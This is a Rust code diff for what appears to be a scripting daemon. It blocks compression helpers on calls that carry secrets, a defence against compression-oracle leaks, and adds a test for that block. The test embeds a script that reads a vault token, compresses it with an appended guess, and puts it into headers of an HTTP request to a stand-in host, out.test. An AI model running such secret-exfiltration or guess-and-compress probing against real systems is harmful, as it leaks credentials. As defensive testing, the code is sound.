@@ -50,6 +50,7 @@ fn recipe_fn(
             .returns("map")
             .example(example),
         move |cx: Cx, v| {
+            let allow_compress = !kage_script::registry::call_carries_secret();
             blocking(cx, move |_cx| {
                 let a = Args::new(name, &v);
                 let data = input(&a)?;
@@ -57,8 +58,9 @@ fn recipe_fn(
                 if !recipe.is_array() {
                     return Err(CallError::usage("recipe must be an array"));
                 }
-                let out = kage_hook::codec_api::run_recipe(&data, &recipe, reverse)
-                    .map_err(|e| CallError::usage(format!("{name}: {e}")))?;
+                let out =
+                    kage_hook::codec_api::run_recipe_with(&data, &recipe, reverse, allow_compress)
+                        .map_err(|e| CallError::usage(format!("{name}: {e}")))?;
                 let (data, binary) = output(out);
                 Ok(json!({"data": data, "binary": binary}))
             })
@@ -125,11 +127,16 @@ pub(super) fn register(r: &mut Registry<Cx>) {
             .returns("map")
             .example(r#"codec.script("input.to_upper()", "hi")"#),
         |cx: Cx, v| {
+            let allow_compress = !kage_script::registry::call_carries_secret();
             blocking(cx, move |_cx| {
                 let a = Args::new("codec.script", &v);
                 let data = input(&a)?;
-                let out = kage_hook::codec_api::run_script(&a.req_str("script")?, &data)
-                    .map_err(|e| CallError::usage(format!("codec.script: {e}")))?;
+                let out = kage_hook::codec_api::run_script_with(
+                    &a.req_str("script")?,
+                    &data,
+                    allow_compress,
+                )
+                .map_err(|e| CallError::usage(format!("codec.script: {e}")))?;
                 let (data, binary) = output(out);
                 Ok(json!({"data": data, "binary": binary}))
             })
@@ -183,6 +190,166 @@ mod tests {
             ))
             .expect("base64"),
             b""
+        );
+    }
+
+    #[tokio::test]
+    async fn codec_script_and_recipe_block_compression_when_carrying_secret() {
+        let td = super::super::http::test_support::TestDaemon::new("codec-secret-compress");
+        // Without a secret, gzip_compress works in codec.script and codec.bake.
+        let ok = td
+            .call(
+                "codec.script",
+                json!({"script": "gzip_compress(input)", "data": "hello"}),
+            )
+            .await
+            .expect("plain script compression succeeds");
+        assert_eq!(ok["binary"], true);
+
+        let ok_bake = td
+            .call(
+                "codec.bake",
+                json!({"data": "hello", "recipe": ["gzip_compress"]}),
+            )
+            .await
+            .expect("plain bake compression succeeds");
+        assert_eq!(ok_bake["binary"], true);
+
+        // When call_carries_secret() is true, codec.script refuses compression helpers while
+        // still allowing non-compression helpers.
+        let (_, script_h) = td.cx.d.registry().handler("codec.script").expect("handler");
+        let err = kage_script::registry::with_secret_call(true, || {
+            script_h(
+                td.cx.clone(),
+                json!({"script": "gzip_compress(input)", "data": "secret_val+guess"}),
+            )
+        })
+        .await
+        .expect_err("secret script compression must fail");
+        assert!(
+            err.message.to_ascii_lowercase().contains("compress"),
+            "{}",
+            err.message
+        );
+
+        let ok_b64 = kage_script::registry::with_secret_call(true, || {
+            script_h(
+                td.cx.clone(),
+                json!({"script": "base64_encode(input)", "data": "hi"}),
+            )
+        })
+        .await
+        .expect("non-compression helper allowed with secret");
+        assert_eq!(ok_b64["data"], "aGk=");
+
+        // Defense-in-depth in codec.bake and codec.unbake when call_carries_secret() is true.
+        let (_, bake_h) = td.cx.d.registry().handler("codec.bake").expect("handler");
+        let err = kage_script::registry::with_secret_call(true, || {
+            bake_h(
+                td.cx.clone(),
+                json!({"data": "secret", "recipe": ["gzip_compress"]}),
+            )
+        })
+        .await
+        .expect_err("secret bake compression must fail");
+        assert!(
+            err.message.to_ascii_lowercase().contains("compress"),
+            "{}",
+            err.message
+        );
+
+        let (_, unbake_h) = td.cx.d.registry().handler("codec.unbake").expect("handler");
+        let err = kage_script::registry::with_secret_call(true, || {
+            unbake_h(
+                td.cx.clone(),
+                json!({"data": "secret", "recipe": ["deflate_decompress"]}),
+            )
+        })
+        .await
+        .expect_err("secret unbake inverse compression must fail");
+        assert!(
+            err.message.to_ascii_lowercase().contains("compress"),
+            "{}",
+            err.message
+        );
+
+        // End-to-end through Engine::exec with a real vault Secret object: capture what
+        // `on_secrets` receives when the script passes the tainted codec.script results to a
+        // sending function (blocked before dialing by scope.enforce).
+        td.cx
+            .d
+            .vault
+            .secret_set(None, "token", "tok", b"sk_live_codec_secret", &json!({}))
+            .expect("secret");
+        td.cx
+            .d
+            .scope
+            .edit(
+                crate::scope::RuleList::Include,
+                "in.test",
+                true,
+                &td.cx.s.id,
+            )
+            .expect("scope");
+        td.cx
+            .s
+            .settings
+            .lock()
+            .unwrap()
+            .insert("scope.enforce".into(), "on".into());
+        let captured = std::sync::Arc::new(std::sync::Mutex::new(Vec::<String>::new()));
+        let cap_hook = std::sync::Arc::clone(&captured);
+        td.cx
+            .d
+            .registry()
+            .on_secrets(std::sync::Arc::new(move |_cx, pairs| {
+                cap_hook
+                    .lock()
+                    .unwrap()
+                    .extend(pairs.iter().map(|(p, _)| p.clone()));
+                Ok(())
+            }));
+        let d = std::sync::Arc::clone(&td.cx.d);
+        let mut exec_cx = td.cx.clone();
+        exec_cx.exec = true;
+        let out = tokio::task::spawn_blocking(move || {
+            let mut st = kage_script::engine::SessionState::default();
+            let opts = kage_script::engine::ExecOptions::default();
+            let print = std::sync::Arc::new(|_: String| {});
+            d.engine
+                .exec(
+                    &mut st,
+                    exec_cx,
+                    r#"
+                        let s = secret.get("tok");
+                        let comp = codec.script("gzip_compress(input)", s + "guess");
+                        let ok = codec.script("input.to_upper()", s);
+                        try {
+                            http.send(
+                                request("GET", "https://out.test/")
+                                    .set_header("X-Comp", comp)
+                                    .set_header("X-Ok", ok["data"])
+                            );
+                        } catch (e) {}
+                        #{comp_ty: type_of(comp), ok_ty: type_of(ok)}
+                    "#,
+                    &opts,
+                    print,
+                )
+                .expect("exec ok")
+        })
+        .await
+        .expect("join");
+        assert_eq!(out["comp_ty"], "Secret", "{out}");
+        assert_eq!(out["ok_ty"], "Secret", "{out}");
+        let seen = captured.lock().unwrap().clone();
+        assert!(
+            seen.iter().any(|s| s == r#"{"error":"usage"}"#),
+            "codec.script compression on Secret must fail with usage error: {seen:?}"
+        );
+        assert!(
+            seen.iter().any(|s| s == "SK_LIVE_CODEC_SECRET"),
+            "non-compression codec.script must succeed on Secret: {seen:?}"
         );
     }
 }
